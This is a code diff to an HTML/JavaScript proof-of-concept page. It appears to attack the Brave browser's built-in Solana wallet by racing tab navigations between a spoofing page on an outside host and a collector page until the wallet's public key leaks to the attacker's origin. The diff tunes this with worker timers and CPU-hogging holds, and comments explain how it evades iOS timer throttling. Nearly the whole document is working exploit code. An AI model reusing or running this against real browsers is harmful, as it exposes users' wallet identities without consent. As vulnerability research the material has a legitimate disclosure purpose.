@@ -2,13 +2,18 @@
 <h2>Page A</h2><p id="h"></p><button id="b">Start</button><pre id="o"></pre>
 <script>
 const q = new URLSearchParams(location.search), V = q.get('v') || 'https://syarif07.my.id/spoofing/auto/', G = new URL('g.html', location.href).href;
-const o = document.getElementById('o'), log = s => { o.textContent += s + '\n'; }, wait = ms => new Promise(r => setTimeout(r, ms));
-const HOG = +(q.get('hog') || 60), LO = +(q.get('lo') || 150), HI = +(q.get('hi') || 1500), MAX = +(q.get('max') || 60), CTL = q.has('ctl');
+const o = document.getElementById('o'), log = s => { o.textContent += s + '\n'; }, tick = new Worker(URL.createObjectURL(new Blob(['onmessage=e=>setTimeout(()=>postMessage(e.data[0]),e.data[1])']))), waits = {}; let wid = 0;
+// Page A is in the background after the tap. iOS slows its timers down there, so a worker keeps the time.
+tick.onmessage = e => { waits[e.data](); delete waits[e.data]; };
+const wait = ms => new Promise(r => { waits[++wid] = r; tick.postMessage([wid, ms]); });
+const HOLD = +(q.get('hold') ?? 100), GAP = +(q.get('gap') || 1), LO = +(q.get('lo') || 100), HI = +(q.get('hi') || 900), MAX = +(q.get('max') || 60), CTL = q.has('ctl');
 document.getElementById('h').textContent = location.host + (CTL ? '  control: V is not opened' : '');
 let w, end, hit = null;
 addEventListener('message', e => { if (e.origin !== location.origin) return; if (e.data.pk && !hit) hit = e.data; if (e.data.end && end) end(); });
-// Page A and the second tab share one process. Short breaks only: Brave's answer to V has to wait, and so arrives after the tab has moved on.
-const hold = async s => { while (!s.off) { const t = performance.now() + HOG; while (performance.now() < t); await wait(0); } };
+// Page A and the second tab share one process. Many holds with very short breaks: Brave's answer to V needs several breaks, and arrives after the tab has moved on.
+const mc = new MessageChannel(); let turn; mc.port1.onmessage = () => turn();
+const pause = () => new Promise(r => { const t = performance.now() + GAP; turn = () => performance.now() < t ? mc.port2.postMessage(0) : r(); mc.port2.postMessage(0); });
+const holds = async s => { while (!s.off) { const t = performance.now() + HOLD; while (performance.now() < t); await pause(); } };
 async function run() {
   o.textContent = ''; hit = null; w = window.open('about:blank');
   let own = 'no wallet'; if (window.solana) { own = 'no'; try { await window.solana.connect({ onlyIfTrusted: true }); own = 'yes'; } catch (e) {} }
@@ -16,8 +21,8 @@ async function run() {
   const t0 = Date.now(); let n = 0;
   while (n < MAX && !hit) {
     n++; const d = LO + Math.random() * (HI - LO), s = {}; if (!CTL) w.location = V + (V.includes('?') ? '&' : '?') + 'n=' + n;
-    await wait(d / 2); hold(s); await wait(d / 2);
-    const done = new Promise(r => { end = r; }); w.location = G + '?n=' + n; await Promise.race([done, wait(5000)]); s.off = 1; await wait(50);
+    await wait(d / 2); if (HOLD) holds(s); await wait(d / 2); // the right moment is not known, so the delay is random
+    const done = new Promise(r => { end = r; }); w.location = G + '?n=' + n; await Promise.race([done, wait(4000)]); s.off = 1; await wait(40);
   }
   log(hit ? 'A HAS THE ADDRESS ' + hit.pk + '\n(' + hit.how + ', try ' + n + ', ' + Math.round((Date.now() - t0) / 1000) + ' s)' : 'nothing after ' + n + ' tries, ' + Math.round((Date.now() - t0) / 1000) + ' s');
 }
